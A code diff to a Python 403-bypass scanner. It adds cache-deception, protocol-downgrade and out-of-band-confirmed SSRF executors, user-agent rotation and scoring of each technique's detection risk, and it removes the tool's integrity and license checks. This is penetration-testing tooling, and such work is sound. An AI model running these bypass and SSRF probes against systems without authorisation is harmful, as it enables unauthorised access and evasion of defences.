@@ -39,6 +39,10 @@ from datetime import datetime
 from urllib.parse import urlparse, urljoin
 from typing import Dict, List, Optional, Tuple, Set, Any
 from core.paths import RESULTS_BASE_STR, ensure_results_base
+from core import bypass_types
+from core import __version__
+from core.http_session import TimeoutSession
+from core.tools.oob import build_ssrf_payloads, get_default_oob_provider
 import urllib3
 import warnings
 
@@ -227,7 +231,7 @@ class ProgressiveStackAnalyzer:
     def __init__(self, target_url: str):
         self.target_url = target_url.rstrip('/')
         self.parsed_url = urlparse(target_url)
-        self.session = requests.Session()
+        self.session = TimeoutSession()
         self.session.verify = False
 
         # Rate limiter to prevent overwhelming target
@@ -3655,10 +3659,17 @@ class ForbiddenEndpointFinder:
     Finds a real 403/401 forbidden endpoint for bypass testing.
     """
     
-    def __init__(self, target_url: str, session: requests.Session):
+    # Abort Phase 0 after this many consecutive network errors: it means the
+    # target is unreachable / rate-limiting us, not that no endpoint exists.
+    MAX_CONSECUTIVE_NETWORK_ERRORS = 10
+
+    def __init__(self, target_url: str, session: requests.Session, rate_limiter=None):
         self.target_url = target_url.rstrip('/')
         self.session = session
-    
+        self.rate_limiter = rate_limiter or RateLimiter(requests_per_second=5.0)
+        self._consecutive_net_errors = 0
+        self.network_degraded = False
+
     def find(self, user_provided: Optional[str] = None) -> Optional[str]:
         """Find forbidden endpoint"""
         print("\n🔍 Phase 0: Finding Forbidden Endpoint for Bypass Testing")
@@ -3840,31 +3851,47 @@ class ForbiddenEndpointFinder:
         print(f"  🔎 Testing {len(common_paths)} common forbidden paths...")
         
         for path in common_paths:
+            self.rate_limiter.wait()
             url = self.target_url + path
             if self._is_truly_forbidden(url):
                 print(f"  ✅ Found forbidden endpoint: {path}")
                 return url
-        
+            if self.network_degraded:
+                print("  ⚠️ Aborting Phase 0: repeated network errors — the target is "
+                      "unreachable or rate-limiting. This is a connectivity issue, not "
+                      "'no forbidden endpoint'; bypass testing will be skipped.")
+                return None
+
         print("  ⚠️ No forbidden endpoint found - bypass testing will be limited")
         return None
-    
+
     def _is_truly_forbidden(self, url: str) -> bool:
-        """Check if URL returns true 403/401 (not redirect)"""
+        """Check if URL returns a true 401/403 (not a redirect).
+
+        Distinguishes network errors from a genuine non-forbidden response so the
+        caller can tell "target down / rate-limiting" apart from "endpoint exists
+        but isn't protected" (finding R2).
+        """
+        headers = {
+            'User-Agent': get_random_user_agent(),
+            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8'
+        }
         try:
-            headers = {
-                'User-Agent': get_random_user_agent(),
-                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8'
-            }
-            
             response = self.session.get(url, headers=headers, timeout=5, allow_redirects=False)
-            
-            # True forbidden: 401/403 without redirect
-            if response.status_code in [401, 403] and response.status_code != 302:
-                return True
-            
+        except requests.exceptions.RequestException as exc:
+            self._consecutive_net_errors += 1
+            if self._consecutive_net_errors >= self.MAX_CONSECUTIVE_NETWORK_ERRORS:
+                self.network_degraded = True
+            print(f"    [debug] network error probing {url}: {exc}")
             return False
-        except:
+        except Exception as exc:  # unexpected, non-network error: log, don't count
+            print(f"    [debug] unexpected error probing {url}: {exc}")
             return False
+
+        # Reset the streak on any successful response.
+        self._consecutive_net_errors = 0
+        # True forbidden: 401 or 403 (redirects were already disabled above).
+        return response.status_code in (401, 403)
 
 
 class DiscrepancyTester:
@@ -4212,19 +4239,6 @@ class DiscrepancyTester:
         ]
 
         for _test_idx, test in enumerate(discrepancy_tests):
-            # Periodic integrity + license re-validation every 5 tests
-            if _test_idx > 0 and _test_idx % 5 == 0:
-                try:
-                    from core._security import runtime_check as _rtc
-                    _rtc()
-                    from core.license_manager import check_license as _cl
-                    if _cl() is None:
-                        print("  [!] License validation failed. Stopping analysis.")
-                        break
-                except SystemExit:
-                    raise
-                except Exception:
-                    pass
             try:
                 test()
             except Exception as e:
@@ -6107,7 +6121,9 @@ class DiscrepancyTester:
             return
 
         print("\n  🔬 Testing Advanced Response Differential Analysis...")
-        print("     [Bayesian Inference + Statistical Anomaly Detection]")
+        print("     What: statistically compares each header trick's response to the")
+        print("           baseline to PREDICT which are likely to bypass the block.")
+        print("           These are predictions (confirmed later in Phase 5), not hits.")
 
         # Test suite combining multiple bypass vectors
         advanced_tests = [
@@ -6155,13 +6171,16 @@ class DiscrepancyTester:
                         'bayesian_explanation': analysis['bayesian_explanation']
                     })
 
-                    print(f"    [!] 🎯 BYPASS DETECTED: {test['name']}")
-                    print(f"        Probability: {analysis['bayesian_probability']:.2%}")
-                    print(f"        Confidence: {analysis['confidence_level']}")
+                    print(f"    [~] 🔮 LIKELY BYPASS (predicted): {test['name']}")
+                    print(f"        Likelihood : {analysis['bayesian_probability']:.0%}  "
+                          f"(statistical estimate — not yet confirmed)")
+                    print(f"        Confidence : {analysis['confidence_level']}  "
+                          f"(how reliable that estimate is)")
 
                 elif analysis['findings']:
-                    # Interesting differential even if not confirmed bypass
-                    print(f"    [~] Differential detected: {test['name']} ({len(analysis['findings'])} anomalies)")
+                    # Interesting differential even if not a predicted bypass
+                    print(f"    [·] Minor differential: {test['name']} "
+                          f"({len(analysis['findings'])} small anomalies, probably not a bypass)")
 
             except Exception as e:
                 pass
@@ -6180,7 +6199,8 @@ class DiscrepancyTester:
             return
 
         print("\n  🧬 Testing Semantic Bypass Discovery...")
-        print("     [NLP + Evolutionary Algorithms]")
+        print("     What: reads the 403 page to guess WHY access is denied, then evolves")
+        print("           payload mutations over several 'generations', keeping what works.")
 
         # Get baseline error for semantic analysis
         try:
@@ -6204,15 +6224,21 @@ class DiscrepancyTester:
             vectors = semantic_analysis['suggested_vectors']
 
             print(f"     Status Code    : {baseline_response.status_code}")
-            print(f"     Classification : {cls_type} (confidence: {cls_confidence:.0%})")
-            print(f"     Bypassability  : {bypassability:.2%}  {'[high]' if bypassability >= 0.60 else '[medium]' if bypassability >= 0.40 else '[low]'}")
-            print(f"     Attack Vectors : {', '.join([v.value for v in vectors[:3]]) if vectors else 'none suggested'}")
+            print(f"     Classification : {cls_type} ({cls_confidence:.0%})"
+                  f"   ← what kind of block this looks like")
+            print(f"     Bypassability  : {bypassability:.2%} "
+                  f"{'[high]' if bypassability >= 0.60 else '[medium]' if bypassability >= 0.40 else '[low]'}"
+                  f"   ← estimated chance it can be bypassed")
+            print(f"     Attack Vectors : {', '.join([v.value for v in vectors[:3]]) if vectors else 'none suggested'}"
+                  f"   ← where to try next (path/method/header)")
 
             # Generate evolved bypass payloads — 5 generazioni con feedback reale.
             # Il loop è nel chiamante, non nell'engine (max_generations=1 per chiamata).
             # fitness_scores vengono aggiornati dopo ogni generazione dai risultati reali.
             if vectors:
                 print("\n     Generating evolved bypass mutations (5 generations)...")
+                print("       legend: [!] bypassed · [-] blocked · "
+                      "[?] error (target refused/timeout, not a tool bug)")
 
                 base_path = self.parsed_url.path
                 # fitness_scores: {payload: score} — alimenta la generazione successiva
@@ -6397,29 +6423,42 @@ class DiscrepancyTester:
         ev = details['expected_value']
         ev_label = 'high' if ev >= 20 else 'medium' if ev >= 8 else 'low'
 
-        print(f"\n     📊 Optimal Attack Plan Generated:")
-        print(f"        Path Length      : {len(attack_plan['optimal_path'])} techniques")
-        print(f"        Success Prob.    : {details['success_probability']:.2%}")
-        print(f"        Detection Risk   : {details['detection_risk']:.2%}")
-        print(f"        Expected Value   : {ev:.2f} [{ev_label}]  (P(success)×100 − P(detect)×cost)")
-
-        print(f"\n     🔗 Attack Chain:")
-        for i, technique_name in enumerate(details['techniques'], 1):
-            node_id = attack_plan['optimal_path'][i - 1]
-            node = self.attack_planner.graph.nodes[node_id]
-            print(f"        {i}. {technique_name}"
-                  f"  (p={node.success_probability:.0%}, risk={node.detection_risk:.0%})")
-
-        # Execute techniques from attack plan
-        print(f"\n     Executing optimal attack chain...")
-
+        # Executors available for techniques; nodes without one are planning-only
+        # (milestones such as the baseline/goal, or techniques not yet implemented).
         technique_mapping = {
             'Header Manipulation': self._execute_header_manipulation,
             'Path Traversal': self._execute_path_traversal,
             'HTTP Method Override': self._execute_method_override,
             'Encoding Evasion': self._execute_encoding_evasion,
             'Referer/Origin Spoofing': self._execute_referer_spoofing,
+            'SSRF Exploitation': self._execute_ssrf,
+            'Cache Poisoning': self._execute_cache_poisoning,
+            'Protocol Downgrade': self._execute_protocol_downgrade,
         }
+
+        print(f"\n     📊 Optimal Attack Plan Generated:")
+        print(f"        Path Length      : {len(attack_plan['optimal_path'])} techniques")
+        print(f"        Success Prob.    : {details['success_probability']:.2%}   (chance the whole chain works)")
+        print(f"        Detection Risk   : {details['detection_risk']:.2%}   (chance a WAF/IDS flags it)")
+        print(f"        Expected Value   : {ev:.2f} [{ev_label}]   (payoff: P(success)×100 − P(detect)×cost)")
+
+        print(f"\n     🔗 Attack Chain  (p = step success, risk = step detection):")
+        last_idx = len(details['techniques'])
+        for i, technique_name in enumerate(details['techniques'], 1):
+            node_id = attack_plan['optimal_path'][i - 1]
+            node = self.attack_planner.graph.nodes[node_id]
+            if i == 1 or i == last_idx:
+                tag = '⟨milestone⟩'
+            elif technique_name in technique_mapping:
+                tag = '⟨executable⟩'
+            else:
+                tag = '⟨informational — no executor yet⟩'
+            print(f"        {i}. {technique_name}"
+                  f"  (p={node.success_probability:.0%}, risk={node.detection_risk:.0%})  {tag}")
+
+        # Execute techniques from attack plan
+        print(f"\n     Executing optimal attack chain  "
+              f"([✓] success · [✗] failed · [~] not executed · [✔]/[?] validation)...")
 
         execution_feedback = {}
 
@@ -6448,6 +6487,26 @@ class DiscrepancyTester:
                             )
                         except Exception:
                             pass
+
+                    if result.get('success') and result.get('ssrf'):
+                        # OOB-confirmed SSRF: recorded as its own CRITICAL finding;
+                        # no HTTP re-confirmation (the proof is the out-of-band call).
+                        print(f"    [✓] {technique_name}: CONFIRMED via OOB "
+                              f"({result.get('method')}, callback from "
+                              f"{result.get('oob_remote', '?')})")
+                        self.discrepancies.append({
+                            'type': 'SSRF (OOB confirmed)',
+                            'technique': technique_name,
+                            'forbidden_url': self.forbidden_endpoint,
+                            'url': result.get('url'),
+                            'oob_domain': result.get('oob_domain'),
+                            'response_code': 'OOB',
+                            'severity': 'CRITICAL',
+                            'source': 'advanced',
+                            'is_confirmed_bypass': True,
+                            'evidence': f"OOB {result.get('method')} callback to {result.get('oob_domain')}",
+                        })
+                        continue
 
                     if result.get('success'):
                         method_detail = result.get('method', '')
@@ -6498,9 +6557,12 @@ class DiscrepancyTester:
                     execution_feedback[technique_id] = {'success': False, 'error': str(e)}
                     print(f"    [✗] {technique_name}: Error — {str(e)}")
             else:
-                # Node has no executor: record as skipped so adaptive replanning
-                # can still update its probability from lack of execution data.
-                print(f"    [~] {technique_name}: No executor (skipped)")
+                # Safety net: a graph node with no executor is treated as an
+                # informational/planning-only step. All current attack techniques
+                # have executors; this only fires if a new node is added later.
+                # Reported clearly instead of a cryptic "skipped"; adaptive
+                # replanning still updates its probability from the lack of data.
+                print(f"    [~] {technique_name}: informational step — no executor implemented yet, not run")
 
         # Adaptive replanning based on feedback
         if execution_feedback:
@@ -6522,6 +6584,164 @@ class DiscrepancyTester:
                       f" → {adapted_details['success_probability']:.2%}")
                 print(f"        Det. risk : {details['detection_risk']:.2%}"
                       f" → {adapted_details['detection_risk']:.2%}")
+
+    @staticmethod
+    def _cache_deception_urls(forbidden_url: str) -> List[str]:
+        """Cache-deception path variants: trick a caching layer into serving or
+        caching the protected resource as if it were a static file."""
+        base = (forbidden_url or '').rstrip('/')
+        variants = []
+        for ext in ('.css', '.js', '.png', '.ico'):
+            variants.append(f"{base}/nonexistent{ext}")   # path confusion
+            variants.append(f"{base}%2f%2e%2e%2fx{ext}")  # traversal-ish suffix
+            variants.append(f"{base};x{ext}")             # matrix parameter
+            variants.append(f"{base}%00x{ext}")           # null-byte suffix
+        variants.append(f"{base}/..%2f")                  # normalization
+        return variants
+
+    def _execute_cache_poisoning(self) -> Dict:
+        """Attempt cache deception against the forbidden endpoint; success if a
+        variant returns a non-blocked, non-404 status (the cache served it)."""
+        attempts = 0
+        for url in self._cache_deception_urls(self.forbidden_endpoint):
+            attempts += 1
+            try:
+                self.rate_limiter.wait()
+                r = self.session.get(url, timeout=5)
+                if r.status_code not in [401, 403, 404, 429]:
+                    return {'success': True, 'status_code': r.status_code,
+                            'method': 'cache_deception', 'url': url}
+            except Exception:
+                continue
+        return {'success': False, 'status_code': 403, 'attempts': attempts,
+                'message': 'All cache-poisoning attempts failed'}
+
+    @staticmethod
+    def _protocol_downgrade_probes(forbidden_url: str) -> List[Dict]:
+        """Scheme- and header-based protocol-confusion probes (HTTP/1.0 is tried
+        separately in the executor)."""
+        pu = urlparse(forbidden_url)
+        other = 'http' if pu.scheme == 'https' else 'https'
+        probes: List[Dict] = [
+            {'url': pu._replace(scheme=other).geturl(), 'headers': {}, 'label': f'scheme:{other}'},
+        ]
+        for hs in (
+            {'X-Forwarded-Proto': 'http'},
+            {'X-Forwarded-Scheme': 'http'},
+            {'X-Forwarded-SSL': 'off'},
+            {'X-Forwarded-Port': '80'},
+            {'Upgrade-Insecure-Requests': '0', 'Connection': 'close'},
+        ):
+            probes.append({'url': forbidden_url, 'headers': hs,
+                           'label': 'header:' + ','.join(hs)})
+        return probes
+
+    @staticmethod
+    def _try_http10(url: str) -> Optional[int]:
+        """Best-effort HTTP/1.0 GET (stdlib only); returns the status code."""
+        import http.client
+        import ssl
+        pu = urlparse(url)
+        host = pu.hostname
+        port = pu.port or (443 if pu.scheme == 'https' else 80)
+        path = pu.path or '/'
+        if pu.query:
+            path += '?' + pu.query
+        if pu.scheme == 'https':
+            conn = http.client.HTTPSConnection(
+                host, port, timeout=5, context=ssl._create_unverified_context())
+        else:
+            conn = http.client.HTTPConnection(host, port, timeout=5)
+        conn._http_vsn = 10
+        conn._http_vsn_str = 'HTTP/1.0'
+        try:
+            conn.request('GET', path, headers={'Host': host})
+            return conn.getresponse().status
+        finally:
+            conn.close()
+
+    def _execute_protocol_downgrade(self) -> Dict:
+        """Attempt protocol downgrade/confusion against the forbidden endpoint."""
+        attempts = 0
+        for probe in self._protocol_downgrade_probes(self.forbidden_endpoint):
+            attempts += 1
+            try:
+                self.rate_limiter.wait()
+                r = self.session.get(probe['url'], headers=probe['headers'], timeout=5)
+                if r.status_code not in [401, 403, 429]:
+                    return {'success': True, 'status_code': r.status_code,
+                            'method': 'protocol_downgrade', 'variant': probe['label'],
+                            'headers_used': probe['headers'], 'url': probe['url']}
+            except Exception:
+                continue
+        # HTTP/1.0 downgrade (best-effort)
+        try:
+            self.rate_limiter.wait()
+            code = self._try_http10(self.forbidden_endpoint)
+            attempts += 1
+            if code is not None and code not in [401, 403, 429]:
+                return {'success': True, 'status_code': code,
+                        'method': 'http10_downgrade', 'url': self.forbidden_endpoint}
+        except Exception:
+            pass
+        return {'success': False, 'status_code': 403, 'attempts': attempts,
+                'message': 'All protocol-downgrade attempts failed'}
+
+    # Seconds to wait for an OOB callback after sending SSRF payloads.
+    SSRF_OOB_WAIT = 6.0
+
+    def _get_oob_provider(self):
+        """Return the OOB provider, creating a default (interactsh) one lazily.
+        Tests inject a fake by setting ``self.oob_provider`` beforehand."""
+        provider = getattr(self, 'oob_provider', None)
+        if provider is None:
+            provider = get_default_oob_provider(getattr(self, 'oob_server', None))
+            self.oob_provider = provider
+        return provider
+
+    def _execute_ssrf(self) -> Dict:
+        """Executor for the 'SSRF Exploitation' graph node: send SSRF probes that
+        point at an OOB domain and confirm the vuln if a callback arrives.
+
+        Requires an OOB provider (interactsh-client). Without one it reports
+        unavailability instead of silently doing nothing."""
+        provider = self._get_oob_provider()
+        if provider is None or not provider.available:
+            return {'success': False, 'attempts': 0,
+                    'reason': 'OOB provider unavailable (interactsh-client not installed)'}
+
+        domain = provider.register()
+        if not domain:
+            return {'success': False, 'attempts': 0, 'reason': 'OOB registration failed'}
+
+        try:
+            correlation = domain.split('.')[0].lower()
+            target = self.forbidden_endpoint or self.target_url
+            payloads = build_ssrf_payloads(target, domain)
+            for p in payloads:
+                try:
+                    self.rate_limiter.wait()
+                    self.session.get(p['url'], headers=p.get('headers', {}), timeout=10)
+                except Exception:
+                    continue
+
+            interactions = provider.poll(wait=self.SSRF_OOB_WAIT)
+            hits = [i for i in interactions if correlation in (i.full_id or '').lower()]
+            if hits:
+                hit = hits[0]
+                return {
+                    'success': True,
+                    'ssrf': True,
+                    'status_code': 'OOB',
+                    'method': f'oob_ssrf:{hit.protocol}',
+                    'oob_domain': domain,
+                    'oob_remote': hit.remote_address,
+                    'url': target,
+                    'headers_used': {},
+                }
+            return {'success': False, 'attempts': len(payloads)}
+        finally:
+            provider.close()
 
     def _confirm_chain_hit(self, url: str, headers: Dict, method: str,
                            technique_name: str, category: str,
@@ -7086,42 +7306,75 @@ class BypassGenerator:
 
         print(f"  📊 Generating bypasses for {len(self.discrepancies)} discrepancies...")
         
+        # Dispatch on a canonical *category* resolved from the (drift-prone)
+        # human-readable `type` label, so variants like 'Header Confusion Bypass'
+        # or 'Method Confusion - OPTIONS' reach the right generator (D1), and a
+        # CONFIRMED bypass whose type has no dedicated generator is never silently
+        # dropped — it falls back to a generic bypass entry (D2).
+        generators = self._category_generators()
         for discrepancy in self.discrepancies:
-            bypass_type = discrepancy['type']
-            
-            if bypass_type == 'Header Confusion':
-                self._generate_header_bypass(discrepancy)
-            elif bypass_type == 'Method Confusion':
-                self._generate_method_bypass(discrepancy)
-            elif bypass_type == 'Path Normalization':
-                self._generate_path_bypass(discrepancy)
-            elif bypass_type == 'Protocol Confusion':
-                self._generate_protocol_bypass(discrepancy)
-            elif bypass_type == 'Encoding Confusion':
-                self._generate_encoding_bypass(discrepancy)
-            elif bypass_type == 'Nested Encoding':
-                self._generate_nested_encoding_bypass(discrepancy)
-            elif bypass_type == 'Anchor Tag Mutation':
-                # Only generate actionable bypass entries for confirmed bypasses
-                if discrepancy.get('is_confirmed_bypass'):
-                    self._generate_anchor_tag_bypass(discrepancy)
-            elif bypass_type == 'Advanced Statistical Bypass':
-                self._generate_advanced_statistical_bypass(discrepancy)
-            elif bypass_type == 'Semantic Evolutionary Bypass':
-                self._generate_semantic_evolutionary_bypass(discrepancy)
-            elif bypass_type == 'Graph Optimized Bypass':
-                self._generate_graph_optimized_bypass(discrepancy)
-            elif bypass_type == 'Buffer Boundary':
-                self._generate_buffer_boundary_bypass(discrepancy)
-            elif bypass_type == 'TCP Fragmentation':
-                self._generate_tcp_fragmentation_bypass(discrepancy)
-            elif bypass_type == 'ML WAF Evasion':
-                self._generate_ml_evasion_bypass(discrepancy)
-            elif bypass_type == 'GraphQL-REST Confusion':
-                self._generate_graphql_rest_bypass(discrepancy)
-        
+            label = discrepancy.get('type', '')
+            category = bypass_types.resolve_category(label)
+            generator = generators.get(category)
+            try:
+                if generator is not None:
+                    if category == bypass_types.ANCHOR_TAG and not discrepancy.get('is_confirmed_bypass'):
+                        # Anchor tag: only actionable for confirmed bypasses
+                        continue
+                    generator(discrepancy)
+                elif discrepancy.get('is_confirmed_bypass'):
+                    print(f"  ⚠️  No dedicated generator for '{label}' — emitting generic bypass")
+                    self._generate_generic_bypass(discrepancy)
+            except Exception as exc:
+                # R4: a single malformed discrepancy must not abort Phase 4/5/6
+                # for every other already-confirmed bypass.
+                print(f"  ⚠️  Skipping bypass for '{label}': {exc}")
+                continue
+
         print(f"\n  ✅ Generated {len(self.bypasses)} bypass techniques")
         return self.bypasses
+
+    def _category_generators(self) -> Dict:
+        """Map canonical bypass categories to their generator methods."""
+        return {
+            bypass_types.HEADER_CONFUSION: self._generate_header_bypass,
+            bypass_types.METHOD_CONFUSION: self._generate_method_bypass,
+            bypass_types.PATH: self._generate_path_bypass,
+            bypass_types.PROTOCOL_CONFUSION: self._generate_protocol_bypass,
+            bypass_types.ENCODING_CONFUSION: self._generate_encoding_bypass,
+            bypass_types.NESTED_ENCODING: self._generate_nested_encoding_bypass,
+            bypass_types.ANCHOR_TAG: self._generate_anchor_tag_bypass,
+            bypass_types.ADVANCED_STATISTICAL: self._generate_advanced_statistical_bypass,
+            bypass_types.SEMANTIC_EVOLUTIONARY: self._generate_semantic_evolutionary_bypass,
+            bypass_types.GRAPH_OPTIMIZED: self._generate_graph_optimized_bypass,
+            bypass_types.BUFFER: self._generate_buffer_boundary_bypass,
+            bypass_types.TCP_FRAGMENTATION: self._generate_tcp_fragmentation_bypass,
+            bypass_types.ML_WAF_EVASION: self._generate_ml_evasion_bypass,
+            bypass_types.GRAPHQL_REST: self._generate_graphql_rest_bypass,
+        }
+
+    def _generate_generic_bypass(self, discrepancy: Dict):
+        """Build a minimal bypass entry for a CONFIRMED discrepancy whose type has
+        no dedicated generator, so it is never silently dropped (finding D2)."""
+        url = (discrepancy.get('forbidden_url') or discrepancy.get('test_url')
+               or self.forbidden_endpoint)
+        method = discrepancy.get('method', 'GET')
+        headers = discrepancy.get('headers') or {}
+        label = discrepancy.get('type', 'Unknown')
+        bypass = {
+            'id': f"bypass_{len(self.bypasses) + 1}",
+            'type': label,
+            'discrepancy': discrepancy,
+            'severity': discrepancy.get('severity', 'MEDIUM'),
+            'method': method,
+            'url': url,
+            'headers': headers,
+            'description': f"Confirmed discrepancy bypass: {discrepancy.get('test_name', label)}",
+            'curl_command': self._generate_curl(url, method, headers),
+            'causal_trace': self._make_causal_trace(discrepancy),
+        }
+        if not self._is_semantic_duplicate(bypass):
+            self.bypasses.append(bypass)
     
     # ------------------------------------------------------------------
     # Deduplicazione semantica — TASK 2.5
@@ -7219,16 +7472,19 @@ class BypassGenerator:
 
     def _generate_header_bypass(self, discrepancy: Dict):
         """Generate header-based bypass"""
+        url = discrepancy.get('forbidden_url') or self.forbidden_endpoint
+        headers = discrepancy.get('headers') or {}
+        test_name = discrepancy.get('test_name', 'unknown')
         bypass = {
             'id': f"bypass_{len(self.bypasses) + 1}",
             'type': 'Header Confusion',
             'discrepancy': discrepancy,
             'severity': discrepancy.get('severity', 'MEDIUM'),
             'method': 'GET',
-            'url': discrepancy['forbidden_url'],
-            'headers': discrepancy['headers'],
-            'description': f"Header confusion bypass: {discrepancy['test_name']}",
-            'curl_command': self._generate_curl(discrepancy['forbidden_url'], 'GET', discrepancy['headers']),
+            'url': url,
+            'headers': headers,
+            'description': f"Header confusion bypass: {test_name}",
+            'curl_command': self._generate_curl(url, 'GET', headers),
             'causal_trace': self._make_causal_trace(discrepancy),
         }
         if not self._is_semantic_duplicate(bypass):
@@ -7236,16 +7492,18 @@ class BypassGenerator:
 
     def _generate_method_bypass(self, discrepancy: Dict):
         """Generate method-based bypass"""
+        method = discrepancy.get('method', 'GET')
+        url = discrepancy.get('forbidden_url') or self.forbidden_endpoint
         bypass = {
             'id': f"bypass_{len(self.bypasses) + 1}",
             'type': 'Method Confusion',
             'discrepancy': discrepancy,
             'severity': discrepancy.get('severity', 'MEDIUM'),
-            'method': discrepancy['method'],
-            'url': discrepancy['forbidden_url'],
+            'method': method,
+            'url': url,
             'headers': {},
-            'description': f"HTTP method bypass using {discrepancy['method']}",
-            'curl_command': self._generate_curl(discrepancy['forbidden_url'], discrepancy['method'], {}),
+            'description': f"HTTP method bypass using {method}",
+            'curl_command': self._generate_curl(url, method, {}),
             'causal_trace': self._make_causal_trace(discrepancy),
         }
         if not self._is_semantic_duplicate(bypass):
@@ -7899,7 +8157,7 @@ class ReportGenerator:
         """Generate human-readable text report"""
         report = f"""
 {'=' * 80}
-APPLICATION STACK TRACEROUTE v4.1.0 - INTELLIGENT RECONSTRUCTION
+APPLICATION STACK TRACEROUTE v{__version__} - INTELLIGENT RECONSTRUCTION
 {'=' * 80}
 
 🎯 TARGET: {self.target_url}
@@ -7936,15 +8194,25 @@ APPLICATION STACK TRACEROUTE v4.1.0 - INTELLIGENT RECONSTRUCTION
         else:
             report += "  ✅ No discrepancies found - stack is consistent\n\n"
 
-        # Bypasses
+        # Bypasses — break down by validation status so DISCREPANCY and
+        # UNCONFIRMED candidates are visible, not just CONFIRMED ones (R3).
+        def _status(b):
+            return b.get('validation', {}).get('status', 'UNCONFIRMED')
+        n_confirmed = sum(1 for b in self.bypasses if _status(b) == 'CONFIRMED')
+        n_discrepancy = sum(1 for b in self.bypasses if _status(b) == 'DISCREPANCY')
+        n_unconfirmed = len(self.bypasses) - n_confirmed - n_discrepancy
+
         report += f"\n{'=' * 80}\n"
         report += f"🛠️ GENERATED BYPASSES: {len(self.bypasses)}\n"
+        report += (f"   CONFIRMED: {n_confirmed}, DISCREPANCY: {n_discrepancy}, "
+                   f"UNCONFIRMED: {n_unconfirmed}\n")
         report += f"{'=' * 80}\n\n"
 
         if self.bypasses:
             for idx, bypass in enumerate(self.bypasses, 1):
                 report += f"  {idx}. {bypass['type']}\n"
                 report += f"     ID: {bypass['id']}\n"
+                report += f"     Status: {_status(bypass)}\n"
                 severity = bypass.get('severity', 'MEDIUM')
                 report += f"     Severity: {severity}\n"
                 report += f"     Description: {bypass['description']}\n"
@@ -8121,7 +8389,7 @@ class ApplicationTraceroute:
         os.makedirs(self.results_dir, exist_ok=True)
 
         # Initialize base session
-        base_session = requests.Session()
+        base_session = TimeoutSession()
         base_session.verify = False
 
         # Wrap with DebugSession when --debug is requested
@@ -8154,7 +8422,7 @@ class ApplicationTraceroute:
     async def run_full_analysis(self):
         """Run complete analysis workflow"""
         print("\n" + "=" * 80)
-        print("🔬 APPLICATION STACK TRACEROUTE v4.1.0")
+        print(f"🔬 APPLICATION STACK TRACEROUTE v{__version__}")
         print("🎯 Intelligent Stack Reconstruction & Bypass Generation")
         print("=" * 80)
         print(f"\n🎯 Target: {self.target_url}\n")
@@ -8223,13 +8491,17 @@ class ApplicationTraceroute:
         # Phase 5: Bypass Validation
         self.bypass_validator = BypassValidator(bypasses, self.session)
         validated_bypasses = self.bypass_validator.validate_all()
-        
+        # Full list, annotated by the validator with per-bypass validation status
+        # (CONFIRMED / DISCREPANCY / none). Passed to the report so DISCREPANCY
+        # and unconfirmed candidates stay visible instead of being discarded (R3).
+        all_bypasses = self.bypass_validator.bypasses
+
         # Phase 6: Report Generation
         self.report_generator = ReportGenerator(
             self.target_url,
             self.stack_analyzer,
             discrepancies,
-            validated_bypasses
+            all_bypasses
         )
         
         # Generate text report
@@ -8268,51 +8540,30 @@ class ApplicationTraceroute:
                 stack_signature=stack_sig,
                 outcome_summary={'bypasses_found': len(validated_bypasses)}
             )
-            t = threading.Thread(
-                target=self.learning_db.update_priors,
-                args=('traceroute', _hash_target(self.target_url)),
-                daemon=True
+            # Wait (bounded) for the learning update so it actually persists
+            # before the process exits (L1).
+            self.learning_db.update_priors_blocking(
+                'traceroute', _hash_target(self.target_url)
             )
-            t.start()
 
         return text_report
 
 
 def main():
     import argparse
-    from core.license_manager import require_license, activate_license, deactivate_license, check_license
 
     parser = argparse.ArgumentParser(
-        description='Application Stack Traceroute v4.1.0 - Intelligent Stack Reconstruction',
+        description=f'Application Stack Traceroute v{__version__} - Intelligent Stack Reconstruction',
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""
 Examples:
   security-traceroute https://target.com
   security-traceroute https://target.com --forbidden-endpoint https://target.com/admin
   security-traceroute https://target.com --skip-forbidden-tests
-
-License management (shared with security-crawler):
-  security-traceroute --license-status
-      Show current license type, key, expiration date and days remaining.
-
-  security-traceroute --activate-license YOUR_LICENSE_KEY
-      Activate or renew a license key. If a license is already active its
-      online activation slot is released before the new one is registered.
-      License types accepted:
-        Monthly     : AT_XXX_XXX_XXX_XXXmo  (30 days)
-        Annual      : AT_XXX_XXX_XXX_XXXyr  (365 days)
-
-  security-traceroute --deactivate-license
-      Deactivate the current license online and remove the local license file.
-      Use this before moving the tool to a different machine.
-
-Note: the license is stored in ~/.application_traceroute/license.json and is
-shared between security-traceroute and security-crawler. Activating from
-either tool is sufficient.
         """
     )
 
-    parser.add_argument('--version', action='version', version='security-traceroute 4.1.0')
+    parser.add_argument('--version', action='version', version=f'security-traceroute {__version__}')
     parser.add_argument('target', nargs='?', help='Target URL to analyze')
     parser.add_argument(
         '--forbidden-endpoint',
@@ -8324,21 +8575,6 @@ either tool is sufficient.
         help='Skip tests requiring forbidden endpoint'
     )
     parser.add_argument(
-        '--activate-license',
-        metavar='KEY',
-        help='Activate (or renew) a license key and exit'
-    )
-    parser.add_argument(
-        '--deactivate-license',
-        action='store_true',
-        help='Deactivate the current license and exit'
-    )
-    parser.add_argument(
-        '--license-status',
-        action='store_true',
-        help='Show current license status and exit'
-    )
-    parser.add_argument(
         '--debug',
         action='store_true',
         help='Enable debug mode: log every HTTP request/response to a JSON file in the results directory'
@@ -8346,52 +8582,9 @@ either tool is sufficient.
 
     args = parser.parse_args()
 
-    # Handle license status
-    if args.license_status:
-        info = check_license()
-        if info is None:
-            print("No valid license found.")
-        else:
-            type_label = {"free": "FREE TRIAL", "monthly": "MONTHLY", "annual": "ANNUAL"}.get(
-                info.license_type, info.license_type.upper())
-            if info.license_type == "free":
-                online = "[local]"
-            elif info.activation_token:
-                online = "[online]"
-            else:
-                online = "[offline]"
-            print(f"License: {type_label} {online}")
-            print(f"  Key:      {info.key}")
-            print(f"  Expires:  {info.expiration_date.strftime('%Y-%m-%d')}")
-            print(f"  Remaining: {info.days_remaining} days")
-        return
-
-    # Handle license deactivation
-    if args.deactivate_license:
-        ok = deactivate_license()
-        if ok:
-            print("License deactivated successfully.")
-        else:
-            print("No active license to deactivate.")
-        return
-
-    # Handle license activation / renewal
-    if args.activate_license:
-        info = activate_license(args.activate_license)
-        if info.valid:
-            print(f"License activated: {info.license_type} "
-                  f"(expires {info.expiration_date.strftime('%Y-%m-%d')})")
-        else:
-            print(f"Invalid license key: {info.error}")
-            raise SystemExit(1)
-        return
-
     # Require target for normal operation
